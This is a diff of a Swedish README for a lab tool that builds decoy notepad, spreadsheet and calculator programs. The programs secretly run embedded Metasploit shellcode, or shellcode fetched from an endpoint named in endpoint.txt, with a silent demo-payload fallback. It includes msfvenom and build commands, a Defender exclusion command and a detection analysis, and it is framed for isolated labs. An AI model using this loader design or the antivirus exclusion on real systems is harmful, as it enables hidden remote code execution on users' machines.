+En endpoint som inte kan nås, som svarar med en annan status än 200, eller som svarar utan JSON och fältet `payload`, är inget fel hos byggaren: det byggda programmet kör då demolasten i filen. Se nästa avsnitt.
 
 I fönstret visas samma meddelande i en dialogruta. Varje fel avslutar med slutkod 2 och bygger ingenting. Själva bygget körs i en tillfällig mapp som tas bort efteråt, även när det misslyckas.
 
 ### Vad endpointprogrammet gör när det startar
 
-Ett program byggt med `--endpoint` innehåller reservadressen och ingen last. Dess säkerhetsgräns skiljer sig från de andra programmens: det kontakter en fjärr-endpoint och kör det endpointen svarar, varje gång det startar, och adressen kommer från en fil. Det som fortfarande inte är byggt: en kommandokanal, fjärråtkomst till datorn, något som skickar data från datorn. Förfrågan bär bara User-Agent. Fönstret öppnas först, som alltid. Lasttråden börjar med att läsa `endpoint.txt` i programmets egen mapp: en rad med en `http://`- eller `https://`-adress av ASCII-tecken, högst 2047 tecken. En byteordningsmarkör, och blanksteg och radbrytningar runt adressen, är tillåtna. En saknad fil, eller något annat innehåll, får programmet att använda adressen från bygget, `http://127.0.0.1:8000/payload` i paketet. Sedan skickar tråden en GET till adressen med Windows egna WinHTTP och User-Agent `NorthDetect Loader/0.2.0`, genom maskinens WinHTTP-proxyinställningar. Timeouten är 5 sekunder för namnet, 5 för anslutningen, 10 för förfrågan och 10 för svaret. Högst 16 MiB läses. Svaret måste ha status 200 och vara JSON; programmet tar den första nyckeln som heter `payload` på valfri nivå, som base64, med minst en byte, och kör bytes genom samma fem minnessteg som demolasten. När något misslyckas (inget svar, annan status, inget JSON, inget fält, inte base64, tomt) säger programmet ingenting: fönstret står kvar och ingen kod körs. `https` med ett certifikat som maskinen inte litar på misslyckas också, och det finns ingen option som ignorerar certifikatfel, medvetet. En felaktig adress i `endpoint.txt` ser ut exakt som ingen endpoint: i båda fallen säger programmet ingenting. Det enda tecknet på en nådd endpoint är raden den loggar själv, `[INFO ] <address> GET /payload 200`.
+Ett program byggt med `--endpoint` innehåller reservadressen och demolasten. Dess säkerhetsgräns skiljer sig från de andra programmens: det kontakter en fjärr-endpoint och kör det endpointen svarar, varje gång det startar, och adressen kommer från en fil. Det som fortfarande inte är byggt: en kommandokanal, fjärråtkomst till datorn, något som skickar data från datorn. Förfrågan bär bara User-Agent. Fönstret öppnas först, som alltid. Lasttråden börjar med att läsa `endpoint.txt` i programmets egen mapp: en rad med en `http://`- eller `https://`-adress av ASCII-tecken, högst 2047 tecken. En byteordningsmarkör, och blanksteg och radbrytningar runt adressen, är tillåtna. En saknad fil, eller något annat innehåll, får programmet att använda adressen från bygget, `http://127.0.0.1:8000/payload` i paketet. Sedan skickar tråden en GET till adressen med Windows egna WinHTTP och User-Agent `NorthDetect Loader/0.2.0`, genom maskinens WinHTTP-proxyinställningar. Timeouten är 5 sekunder för namnet, 5 för anslutningen, 10 för förfrågan och 10 för svaret. Högst 16 MiB läses. Svaret måste ha status 200 och vara JSON; programmet tar den första nyckeln som heter `payload` på valfri nivå, som base64, med minst en byte, och kör bytes genom samma fem minnessteg som demolasten. När något misslyckas (inget svar, annan status, inget JSON, inget fält, inte base64, tomt) kör programmet i stället demolasten i filen och säger ingenting om det. `https` med ett certifikat som maskinen inte litar på misslyckas också, och det finns ingen option som ignorerar certifikatfel, medvetet. En felaktig adress i `endpoint.txt` ser ut exakt som ingen endpoint. Det enda tecknet på en nådd endpoint är raden den loggar själv, `[INFO ] <address> GET /payload 200`. Pekar adressen på en maskin som inte svarar kommer reservlasten efter timeouterna; lyssnar ingenting på adressen vägras anslutningen direkt.
 
 ### Hjälpmenyn
 
@@ -573,7 +577,8 @@ labbtester med skriftligt tillstånd. Den bygger ett ofarligt
 demonstrationsprogram med ett fungerande fönster: anteckningar, ett kalkylark
 eller en kalkylator. Demolasten öppnar Kalkylatorn och gör ingenting annat. I
 en isolerad labb kan --payload ge en egen last, och --endpoint låta programmet
-hämta den från en REST-endpoint som svarar med JSON, när det startar.
+hämta den från en REST-endpoint som svarar med JSON, när det startar; utan
+svar körs demolasten.
 
 options:
   -h, --help            show this help message and exit
@@ -590,7 +595,8 @@ options:
                         med Windows egna WinHTTP, endast för isolerad labb.
                         Programmet läser endpoint.txt bredvid sig först och
                         använder den här adressen när den filen saknas eller
-                        inte håller någon giltig adress
+                        inte håller någon giltig adress. När ingen endpoint
+                        svarar körs demolasten i filen i stället
   --icon ICON           .ico-fil som programmets ikon
   --reference           bygg en referensversion: samma fönster, men utan last
                         och shellcode
@@ -639,12 +645,12 @@ Utdata: bannern, sedan `[INFO ] Building dist/Anteckningar.exe` och `[ OK  ] Bui
 ### 3. Kör det i ett isolerat Windows-labb
 
 1. **Börja med referensversionen.** Den innehåller ingen last, så gränssnittet kan ses och testas utan något undantag i Defender (exempel 1).
-2. **Kopiera filen, paketet eller mappen `windows`** till en isolerad virtuell Windows-maskin som inte har några delade mappar och ingen åtkomst till något du inte har råd att förlora. `Kalkylator-endpoint.exe` behöver en endpoint som svarar: referensendpointen på samma maskin (maskinen behöver Python 3 för den), eller på en annan maskin i labbet med sin adress i `endpoint.txt`.
+2. **Kopiera filen, paketet eller mappen `windows`** till en isolerad virtuell Windows-maskin som inte har några delade mappar och ingen åtkomst till något du inte har råd att förlora. `Kalkylator.exe` behöver ingenting. För att se lasten komma från en endpoint kör referensendpointen på samma maskin (maskinen behöver Python 3 för den), eller på en annan maskin i labbet med sin adress i `endpoint.txt`.
 3. **Lägg till labbmappen i Defenders undantag**, annars tar Defender bort filen. I PowerShell som administratör:
    ```powershell
    Add-MpPreference -ExclusionPath C:\labb
    ```
-4. **Starta filen.** Väntat resultat: fönstret öppnas, Kalkylatorn startar och fönstret står kvar tills du stänger det. För `Kalkylator-endpoint.exe` är det här **inte verifierat:** ägaren öppnade det tidigare bygget två gånger 2026-12-15; fönstret öppnades och ingen Kalkylator, den andra gången med endpointen som inte kördes. Det väntade resultatet är detsamma, med endpointen svarande.
+4. **Starta filen.** Väntat resultat: fönstret öppnas, Kalkylatorn startar och fönstret står kvar tills du stänger det. För `Kalkylator.exe` är det här **inte verifierat:** ägaren öppnade det tidigare bygget, som inte hade någon reservlast, två gånger 2026-12-15; fönstret öppnades och ingen Kalkylator. Det väntade resultatet: kalkylatorfönstret och Windows Kalkylatorn, och med endpointen körande dess rad i endpointens fönster.
 5. **Ta bort undantaget när du är klar**, och radera filerna:
    ```powershell
    Remove-MpPreference -ExclusionPath C:\labb
@@ -658,12 +664,12 @@ Referensendpointen serverar demolasten som JSON. Starta den och bygg ett program
 
 ```bash
 python3 endpoint_server.py --port 8765 &
-python3 build_loader.py --skin calc --endpoint http://127.0.0.1:8765/payload --out dist/Kalkylator-endpoint.exe
+python3 build_loader.py --skin calc --endpoint http://127.0.0.1:8765/payload --out dist/Kalkylator.exe
 ```
 
-Utdata från det andra kommandot: bannern, sedan `[INFO ] Fallback endpoint, used by the program when endpoint.txt next to it is missing or invalid: http://127.0.0.1:8765/payload`, sedan `[INFO ] Building dist/Kalkylator-endpoint.exe` och `[ OK  ] Built dist/Kalkylator-endpoint.exe` med filens storlek och SHA-256. Inget frågas endpointen när programmet byggs: filen `Kalkylator-endpoint.exe` innehåller inga lastbytes, adressen som en UTF-16-sträng och `WINHTTP.dll` i sin importtabell.
+Utdata från det andra kommandot: bannern, sedan `[INFO ] Fallback endpoint, used by the program when endpoint.txt next to it is missing or invalid: http://127.0.0.1:8765/payload`, sedan `[INFO ] Building dist/Kalkylator.exe` och `[ OK  ] Built dist/Kalkylator.exe` med filens storlek och SHA-256. Inget frågas endpointen när programmet byggs. Filen `Kalkylator.exe` innehåller adressen som en UTF-16-sträng, `WINHTTP.dll` i sin importtabell och demolasten en gång, som reservlast.
 
-`python3 make_release.py` gör paketet `dist/northdetect-loader-0.2.0-win64.zip`: `[INFO ] Building Kalkylator-endpoint.exe`, sedan `[ OK  ] Built` med filens storlek och SHA-256. Paketet innehåller det programmet, `endpoint.txt`, en `Readme.txt` och `SHA256SUMS`. Samma fyra filer finns i mappen `windows` i repot och i paketet på releasesidan.
+`python3 make_release.py` gör paketet `dist/northdetect-loader-0.2.0-win64.zip`: `[INFO ] Building Kalkylator.exe`, sedan `[ OK  ] Built` med filens storlek och SHA-256. Paketet innehåller det programmet, `endpoint.txt`, en `Readme.txt` och `SHA256SUMS`. Samma fyra filer finns i mappen `windows` i repot och i paketet på releasesidan.
 
 **Adressen: `endpoint.txt`.** Programmet läser den här filen i sin egen mapp vid varje start. Som den levereras innehåller den en rad, `http://127.0.0.1:8000/payload`. För en endpoint på en annan maskin startar du endpointen där på den maskinens adress, och ändrar raden:
 
@@ -677,7 +683,7 @@ http://10.0.0.5:8000/payload
 
 Inget nytt bygge behövs. Raden måste vara en `http://`- eller `https://`-adress av ASCII-tecken, högst 2047 tecken. Utan filen, eller med något annat innehåll, använder programmet adressen från bygget. Kommandot med `--host` kördes inte: bara `127.0.0.1` testades.
 
-**När programmet startar: inte verifierat.** Det här är vad källkoden gör, inte något som har setts. `Kalkylator-endpoint.exe` öppnar sitt kalkylatorfönster. Dess lasttråd läser `endpoint.txt`; utan filen frågar den `http://127.0.0.1:8765/payload`. Endpointen svarar med demolasten som JSON och loggar `[INFO ] 127.0.0.1 GET /payload 200`: det är raden att leta efter i labbet. Programmet kör bytes genom samma fem minnessteg som demolasten. När endpointen inte kör öppnas fönstret och mer händer inte. I ägarens två körningar av det tidigare bygget 2026-12-15 öppnades fönstret och ingen Kalkylator; den andra gången kördes inte endpointen, och orsaken till den första är inte fastställd. En egen endpoint är en egen last: labbreglerna i [användarguiden](docs/user-guide.md) gäller.
+**När programmet startar: inte verifierat.** Det här är vad källkoden gör, inte något som har setts. `Kalkylator.exe` öppnar sitt kalkylatorfönster. Dess lasttråd läser `endpoint.txt`; utan filen frågar den `http://127.0.0.1:8765/payload`. Endpointen svarar med demolasten som JSON och loggar `[INFO ] 127.0.0.1 GET /payload 200`: det är raden att leta efter i labbet. Programmet kör bytes genom samma fem minnessteg som demolasten. När endpointen inte kör kör tråden i stället demolasten i filen, och Windows Kalkylatorn öppnas ändå. I ägarens två körningar av det tidigare bygget, utan reservlast, 2026-12-15 öppnades fönstret och ingen Kalkylator; den andra gången kördes inte endpointen, och orsaken till den första är inte fastställd. En egen endpoint är en egen last: labbreglerna i [användarguiden](docs/user-guide.md) gäller.
 
 ## Testning
 
@@ -689,18 +695,18 @@ python3 -m pytest -q
 
 | Kontroll | Linux (2026-12-15) | Windows |
 | --- | --- | --- |
-| Automatiserade tester | 76 godkända, 3 hoppade över | 70 godkända på en Windows-runner hos GitHub; testerna med last kördes inte |
-| Tester utan last på en Windows-runner hos GitHub (arbetsflödet "Windows reference tests") | Inte aktuellt | **70 godkända, 9 avmarkerade** 2026-12-15, i körning [49644721745](https://github.com/jennie-cyber/northdetect-loader/actions/runs/49644721745), den sista av tio körningar den dagen. Arbetsflödet startar bara för hand |
+| Automatiserade tester | 76 godkända, 3 hoppade över | 69 godkända på en Windows-runner hos GitHub; testerna med last kördes inte |
+| Tester utan last på en Windows-runner hos GitHub (arbetsflödet "Windows reference tests") | Inte aktuellt | **69 godkända, 10 avmarkerade** 2026-12-16, i körning [49767184399](https://github.com/jennie-cyber/northdetect-loader/actions/runs/49767184399), den andra körningen den dagen: den första avbröts. Tio körningar dagen före. Arbetsflödet startar bara för hand |
 | Programmen byggs för de tre skalen och är fönsterprogram (GUI-subsystem) med demolast, sin versionsinformation, sin standardikon och manifestet | Godkänt | Ej kört |
 | Ett program byggt utan `--payload` innehåller demolasten, 296 bytes plus avslutande nolla, exakt en gång | Godkänt | Ej kört |
 | En egen last bäddas in byte för byte | Godkänt | Ej kört: testet har markeringen `payload` |
-| Ett endpointprogram byggs: adressen i UTF-16LE, filnamnet `endpoint.txt`, `WINHTTP.dll` och filfunktionerna importerade, inget `WriteFile`, inga lastbytes, de fem stegen närvarande | Godkänt | Godkänt på en Windows-runner hos GitHub |
+| Ett endpointprogram byggs: adressen i UTF-16LE, filnamnet `endpoint.txt`, `WINHTTP.dll` och filfunktionerna importerade, inget `WriteFile`, demolasten exakt en gång som reservlast, de fem stegen närvarande | Godkänt | Godkänt på en Windows-runner hos GitHub |
 | Raden i `endpoint.txt`: 14 svar i ren C, lästa av `decode_probe endpoint` | Godkänt, med maskinens egen C-kompilatorn | Godkänt på en Windows-runner hos GitHub |
 | Kalkylatorskalet håller sina tangenter, sin display och sina meddelanden | Godkänt | Godkänt på en Windows-runner hos GitHub |
 | Kalkylatorn: tjugo tangenter efter sin etikett, `7 + 8 = 15`, `9 × 6 = 54`, `5 ÷ 0` ger ett meddelande, `1,5 − 1 = 0,5`, backsteg, statusradens uttryck, och samma tangenter inmatade på tangentbordet (`ui_probe.exe calc`) | Hoppat över: Windows-program | **Godkänt** på en Windows-runner hos GitHub: 30 kontroller, 0 misslyckade, vid 96 DPI |
 | JSON-fältet `payload` och base64 läses i ren C: 19 svar och en last på 300 bytes (20 tester) | Godkänt, med maskinens egen C-kompilatorn | Godkänt på en Windows-runner hos GitHub, med runerns MinGW |
 | Sju felaktiga adresser och två förbjudna kombinationer avvisas | Godkänt | Ej kört |
-| Endpointprogrammet: `endpoint.txt` läst, en GET med WinHTTP när det startar, lasten körd | Inte möjligt: Linux har inget sätt att köra det | **Inte sett fungera.** Ägaren öppnade det tidigare bygget två gånger 2026-12-15: fönstret öppnades och ingen Kalkylator; den andra gången kördes inte endpointen |
+| Endpointprogrammet: `endpoint.txt` läst, en GET med WinHTTP när det startar, svaret kört, eller demolasten när ingenting hämtas | Inte möjligt: Linux har inget sätt att köra det | **Har inte setts köras.** Ägaren öppnade det tidigare bygget, utan reservlast, två gånger 2026-12-15: fönstret öppnades och ingen Kalkylator; den andra gången kördes inte endpointen |
 | Manifestet namnger programmet och slår på Windows tema | Godkänt | Godkänt på en Windows-runner hos GitHub |
 | Referensprogrammen innehåller ingen shellcode och ingen minnes- eller trådfunktion från loadern | Godkänt | Godkänt på en Windows-runner hos GitHub |
 | En egen ikon bäddas in som resurs | Godkänt | Ej kört |
@@ -723,7 +729,7 @@ Kommandon, miljö och fullständiga resultat: [docs/test-results.md](docs/test-r
 
 ### Verktyget kör den last det byggs med
 
-Byggaren bäddar in demolasten från `src/payload_demo.h`, eller bytes i en lastfil som ges med `--payload`. Den kontrollerar inte vad en last gör. Ett program byggt utan `--payload` innehåller demolasten exakt en gång: ett test kontrollerar det för båda skalen. Ett program byggt med `--payload` innehåller exakt bytes i den filen. Ett program byggt med `--endpoint` innehåller ingen last alls: det kontakter endpointen och kör vad endpointen än svarar, varje gång det startar. Adressen kommer från `endpoint.txt` bredvid programmet. Byggaren själv ger ingen nätverkstrafik. Det byggda programmet öppnar ingen anslutning, oavsett på vilket sätt dess last gavs, utom endpointprogrammet: det läser en fil, `endpoint.txt`, och öppnar en anslutning när det startar. Bygg bara med laster du har genererat själv och förstår, och bara i det isolerade labbet. Tekniken är en loaders teknik, och nästa avsnitt säger vad det innebär.
+Byggaren bäddar in demolasten från `src/payload_demo.h`, eller bytes i en lastfil som ges med `--payload`. Den kontrollerar inte vad en last gör. Ett program byggt utan `--payload` innehåller demolasten exakt en gång: ett test kontrollerar det för de tre skalen. Ett program byggt med `--payload` innehåller exakt bytes i den filen. Ett program byggt med `--endpoint` innehåller demolasten och frågar endpointen först: det kör vad endpointen än svarar, varje gång det startar, och demolasten när ingenting svaras. Adressen kommer från `endpoint.txt` bredvid programmet. Byggaren själv ger ingen nätverkstrafik. Det byggda programmet öppnar ingen anslutning, oavsett på vilket sätt dess last gavs, utom endpointprogrammet: det läser en fil, `endpoint.txt`, och öppnar en anslutning när det startar. Bygg bara med laster du har genererat själv och förstår, och bara i det isolerade labbet. Tekniken är en loaders teknik, och nästa avsnitt säger vad det innebär.
 
 ### Statisk analys och dynamisk analys
 
@@ -736,7 +742,7 @@ Byggaren bäddar in demolasten från `src/payload_demo.h`, eller bytes i en last
 
 Ett referensprogram visar samma bild utan de två första punkterna: inga lastbytes, och ingen minnes- eller trådfunktion bland importerna från programmets egen kod.
 
-Endpointprogrammet visar den första punkten annorlunda: inga lastbytes och ingen `calc.exe`-sträng, men adressen och filnamnet `endpoint.txt` som UTF-16-strängar, `WINHTTP.dll`, och filfunktionerna `CreateFileW` och `ReadFile` i importtabellen. Alla är nya indikatorer för det programmet. Det har fortfarande den andra punkten, och en nätverksanslutning till endpointen när det startar. Vilket namn Defender ger det är inte känt: ägarens enda körning 2026-12-15 säger ingenting om Defender.
+Endpointprogrammet visar den första punkten som de andra gör, eftersom det innehåller demolasten en gång, och lägger till adressen och filnamnet `endpoint.txt` som UTF-16-strängar, `WINHTTP.dll`, och filfunktionerna `CreateFileW` och `ReadFile` i importtabellen. Alla är nya indikatorer för det programmet. Det har fortfarande den andra punkten, och en nätverksanslutning till endpointen när det startar. Vilket namn Defender ger det är inte känt: filen har aldrig skannats, och samma detektion som för demonstrationsprogrammen förväntas.
 
 **Dynamisk analys** tittar på programmet medan det kör. I ett program utan `--endpoint` skulle den se:
 
@@ -750,7 +756,7 @@ Den första listan räcker för en signatursökning. Den andra listan är det be
 
 | Metod | Vad den jämför | Vad den hittar i det här programmet |
 | --- | --- | --- |
-| Signaturbaserad | Filens bytes och strängar mot kända mönster | Metasploit-shellcoden, lagrad okrypterad. Defender rapporterar `Trojan:Win64/Meterpreter.E`. Endpointprogrammet innehåller ingen shellcode, men `WINHTTP.dll` och adressen som en UTF-16-sträng |
+| Signaturbaserad | Filens bytes och strängar mot kända mönster | Metasploit-shellcoden, lagrad okrypterad. Defender rapporterar `Trojan:Win64/Meterpreter.E`. Endpointprogrammet innehåller samma shellcode, och också `WINHTTP.dll` och adressen som en UTF-16-sträng |
 | Heuristisk | Regler om filen: packare, ovanliga sektioner, import som sällan förekommer tillsammans | Körbart minne bredvid ett grafiskt program, osignerad fil. För endpointprogrammet också `WINHTTP.dll` bredvid fönsterfunktioner. Inte testat |
 | Beteendebaserad | Vad processen gör: minne som blir körbart, trådar utanför moduler, barnprocesser | Precis vad lasttråden gör. För endpointprogrammet också en anslutning när det startar. Inte testat: ingen EDR användes i labben |
 
@@ -770,7 +776,7 @@ Observationerna gjordes 2026-12-06 och 2026-12-08 i labbens virtuella Windows-ma
 | Defender reagerade när release-ZIP:en för version 0.1.0 laddades ner från GitHub; hotnamnet som visades noterades inte | Observerat av användaren, uppgifter saknas |
 | På release-ZIP:en och de tre programmen i version 0.1.0 rapporterade Defender `Trojan:Win64/Meterpreter.E` och `HackTool:Win32/PowerSploit.A`. Vilken fil som gav vilken detektion noterades inte | Observerat av användaren 2026-12-08 |
 | Defender rapporterar samma namn för programmen i version 0.2.0 | **Inte verifierat.** De innehåller samma lastbytes, så samma detektion förväntas |
-| Defender rapporterar samma namn för endpointprogrammet | **Inte verifierat.** Programmet innehåller inga lastbytes och har aldrig körts |
+| Defender rapporterar samma namn för `Kalkylator.exe` | **Inte verifierat.** Den innehåller samma lastbytes, så samma detektion förväntas; filen har aldrig skannats |
 | Defender lämnar referensprogrammen ifred | **Inte verifierat.** De innehåller ingen shellcode |
 | Vad som händer när ett program körs utan Defender-undantag | Inte verifierat |
 | Beteendebaserad detektion, till exempel med en EDR | Inte verifierat |
@@ -786,7 +792,7 @@ msfvenom -p windows/x64/exec CMD='C:\Windows\System32\calc.exe' EXITFUNC=thread 
 
 Den är 296 bytes. Den slår upp tre funktioner från `kernel32.dll` (`WinExec`, `GetVersion`, `ExitThread`) och en från `ntdll.dll` (`RtlExitUserThread`), startar Kalkylatorn och avslutar sin egen tråd. Den rör inga filer, öppnar ingen anslutning och samlar in ingenting. Se [den tekniska noten](docs/architecture.md#the-demo-payload).
 
-**Demolasten är ofarlig. Tekniken är det inte.** En loader kör den shellcode som den är byggd med, och den döljer att den gör det bakom ett normalt seende fönster. För endpointprogrammet betyder "byggd med": vad dess endpoint än svarar när det startar. Med en annan last skulle samma program kunna kryptera filer, registrera tangenttryck eller öppna en dörr till en angripare. Tre saker följer:
+**Demolasten är ofarlig. Tekniken är det inte.** En loader kör den shellcode som den är byggd med, och den döljer att den gör det bakom ett normalt seende fönster. För endpointprogrammet betyder det: vad dess endpoint än svarar när det startar, eller annars demolasten. Med en annan last skulle samma program kunna kryptera filer, registrera tangenttryck eller öppna en dörr till en angripare. Tre saker följer:
 
 1. Behandla varje loader som farlig, vad författaren än säger om den, och bedöm den efter vad ett säkerhetsprogram och en analys visar.
 2. Bygg bara med laster du har genererat själv och förstår. NorthDetect Loader kontrollerar inte vad en last gör, och ett endpointprogram kör vad dess endpoint än svarar, varje gång det startar.
@@ -815,18 +821,18 @@ Projektets egna tester räknar om varje värde i båda paketen och jämför med 
 - Antivirus känner igen demolasten. Verktyget visar hur en loader ser ut för en användare; det är inte gjort för att undvika upptäckt.
 - Releasen innehåller bara ett program, endpointprogrammet. De två demonstrationsprogrammen med demolasten skapas fortfarande av byggaren, men de finns inte i paketet, mappen `windows` eller releasen.
 - Demonstrationsprogrammen, som byggaren fortfarande skapar, har körts en gång på Windows: ägaren startade båda 2026-12-15, och båda öppnade Kalkylatorn. Fönstret efter starten skrevs inte ner för dem. Referensprogrammen, som har samma fönster, godkändes i gränssnittstestet på en Windows-runner hos GitHub (Windows Server 2025, 96 DPI): fönstret, menykommandona, snabbtangenterna, statusraden, ikonen och layouten fungerar där. Utseendet på en riktig skärm och andra displayskalor har inte setts.
-- Arbetsflödet för GitHub Actions kördes tio gånger 2026-12-15; den sista körningen godkände alla steg. Det andra arbetsflödet, `windows-endpoint.yml`, är förberett och har inte körts: det väntar på ägaren. Arbetsflödet startar bara för hand och kan inte kontrollera allt: en session utan interaktivt skrivbord hoppar över tangentbordskontrollerna i gränssnittstestet, och displayskalan och utseendet på fönstren kräver en person vid en Windows-maskin.
-- Byggarens fönster, dess dialogrutor och felmeddelanden är på svenska, och likaså de byggda fönstren (menynamn, titlar, kolumnrubriker, exempelrader). Kommandoraden är engelsk som standard och svensk med `--lang sv`.
+- Arbetsflödet för GitHub Actions kördes tio gånger 2026-12-15 och två gånger 2026-12-16; den sista körningen godkände alla steg. Det andra arbetsflödet, `windows-endpoint.yml`, är förberett och har inte körts: det väntar på ägarens uttryckliga beslut, eftersom reservlasten skulle köras på runern om hämtningen misslyckades. Arbetsflödet startar bara för hand och kan inte kontrollera allt: en session utan interaktivt skrivbord hoppar över tangentbordskontrollerna i gränssnittstestet, och displayskalan och utseendet på fönstren kräver en person vid en Windows-maskin.
 - Kalkylatorns utseende på en riktig skärm, och vid andra displayskalor än 96 DPI, har inte setts. Dess fönster, tangenter och uträkningar godkändes i gränssnittstestet på en Windows-runner hos GitHub.
+- Byggarens fönster, dess dialogrutor och felmeddelanden är på svenska, och likaså de byggda fönstren (menynamn, titlar, kolumnrubriker, exempelrader). Kommandoraden är engelsk som standard och svensk med `--lang sv`.
 - Bannerns färger är kontrollerade i en terminal bara på Linux. Windows Terminal, PowerShell och cmd har inte setts.
 - Kalkylarket visar en tabell med exempelrader. Det räknar inte.
 - Decoyn imiterar programtyper, inte en dokumentfil som ett Excel-ark, och den öppnar och sparar inga filer.
 - Lasten körs en gång, vid start. En egen last måste avsluta sin egen tråd, annars stängs fönstret så fort lasten är klar.
 - Byggaren granskar inte en last. Varje fil som ges med `--payload` bäddas in i programmet, och endpointprogrammet kör alla bytes som endpointen returnerar i JSON-fältet `payload`.
 - `--endpoint` finns bara på kommandoraden. Byggarens fönster har inget fält för den.
-- Endpointprogrammet har inte setts fungera någonstans. Ägaren öppnade det tidigare bygget på en Windows-maskin 2026-12-15: fönstret öppnades och ingen Kalkylator. Den sista gången kördes inte endpointen; orsaken till den första är inte fastställd, eftersom programmet säger ingenting när hämtningen misslyckas. Linux har inget sätt att köra det.
+- `Kalkylator.exe` har inte setts köras, varken med en endpoint som svarar eller utan en; reservlasten följer av källkoden. Ägaren öppnade det tidigare bygget, utan reservlast, på en Windows-maskin 2026-12-15: fönstret öppnades och ingen Kalkylator. Den andra gången kördes inte endpointen; orsaken till den första är inte fastställd. Linux har inget sätt att köra det.
 - Endpointprogrammets adress står i en fil i klartext bredvid det. Den som kan skriva i den mappen kan peka programmet mot en annan endpoint, och programmet kontrollerar inte vad endpointen svarar. Reservadressen från bygget syns i filen som en UTF-16-sträng.
-- En misslyckad hämtning är tyst: en felaktig adress i `endpoint.txt` ser ut exakt som ingen endpoint. Det enda tecknet är raden i endpointens eget fönster.
+- En misslyckad hämtning är tyst: en felaktig adress i `endpoint.txt` ser ut exakt som ingen endpoint, och i båda fallen kör demolasten. Det enda tecknet på en hämtad last är raden i endpointens eget fönster. Pekar adressen på en maskin som inte svarar kommer Kalkylatorn efter timeouterna.
 - Endpointprogrammet kontakter en fjärr-endpoint och kör det endpointen svarar, varje gång det startar. Det har fortfarande ingen kommandokanal, ingen fjärråtkomst till datorn, och det skickar ingen data från datorn: förfrågan bär bara User-Agent.
 - Endpointprogrammet öppnar en anslutning när det startar, till endpointen. Program byggda utan `--endpoint` öppnar ingen.
 - Fönsterklassen heter `DecoyLoaderWindow`, och **Hjälp → Om** namnger verktyget. Båda är lätta att hitta för den som tittar.
